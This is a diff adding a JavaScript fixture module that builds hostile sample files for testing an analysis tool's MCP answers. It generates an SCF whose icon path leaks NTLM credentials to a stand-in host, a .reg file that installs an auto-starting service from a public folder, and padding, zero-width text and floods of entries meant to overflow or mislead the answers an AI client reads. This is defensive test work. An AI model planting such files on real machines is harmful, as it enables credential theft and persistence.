@@ -1,0 +1,62 @@
+'use strict';
+// ════════════════════════════════════════════════════════════════════════════
+// mcp-hostile.js — files built to push the MCP tools' answers off their
+// rules: text of the file where Loupe's words are, answers over their
+// budget, rows that hide another, a first screen that says nothing was
+// found. Each builder returns the bytes (a Buffer); none reads a file.
+//
+//   scf(sections)            a Shell Command File: [[name, [[key, value]]]]
+//   manySections(n, len, w)  an SCF whose n section names are `len` long and
+//                            start with `w`, after a section that leaks NTLM
+//   jar(manifest, files)     a JAR: a MANIFEST.MF of [[key, value]] and
+//                            [[name, text]] members
+//   urls(n, host)            a text file of n distinct URLs
+//   hiddenText(n)            n characters of text, most of them invisible
+//                            (zero-width), which the answers show as
+//                            ⟨U+XXXX⟩ (eight for one)
+//   manyMembers(n, text)     a ZIP of n small text members
+//   reg(key)                 a .reg file that adds a service under `key`
+// ════════════════════════════════════════════════════════════════════════════
+
+const ZD = require('./zip-damage.js');
+
+function scf(sections) {
+  return Buffer.from(sections.map(([name, kv]) => '[' + name + ']\r\n' + kv.map(([k, v]) => k + '=' + v + '\r\n').join('')).join(''));
+}
+
+function manySections(n, len, w) {
+  const secs = [['Shell', [['Command', '2'], ['IconFile', '\\\\example.invalid\\s\\i.ico']]]];
+  for (let i = 0; i < n; i++) {
+    const name = (w + ' ' + String(i).padStart(4, '0') + ' ').padEnd(len, 'x');
+    secs.push([name, [['K' + i, 'v' + i]]]);
+  }
+  return scf(secs);
+}
+
+function jar(manifest, files) {
+  const mf = 'Manifest-Version: 1.0\r\n' + manifest.map(([k, v]) => k + ': ' + v + '\r\n').join('') + '\r\n';
+  return ZD.zip([['META-INF/MANIFEST.MF', mf]].concat((files || []).map(([n, t]) => [n, t])));
+}
+
+function urls(n, host) {
+  const out = [];
+  for (let i = 0; i < n; i++) out.push('https://h' + String(i).padStart(4, '0') + '.' + (host || 'example.invalid') + '/p/' + i);
+  return Buffer.from(out.join('\n') + '\n');
+}
+
+function hiddenText(n) {
+  const run = 'ab\u200B\u200C\u200D\u2060\u200B\u200C\u200D\n';
+  return Buffer.from(run.repeat(Math.ceil(n / run.length)).slice(0, n));
+}
+
+function manyMembers(n, text) {
+  const files = [];
+  for (let i = 0; i < n; i++) files.push(['m' + String(i).padStart(5, '0') + '.txt', (text || 'member ') + i + '\n', { store: true }]);
+  return ZD.zip(files);
+}
+
+function reg(key) {
+  return Buffer.from('Windows Registry Editor Version 5.00\r\n\r\n[' + key + ']\r\n"ImagePath"="C:\\\\Users\\\\Public\\\\u.exe"\r\n"Start"=dword:00000002\r\n');
+}
+
+module.exports = { scf, manySections, jar, urls, hiddenText, manyMembers, reg };
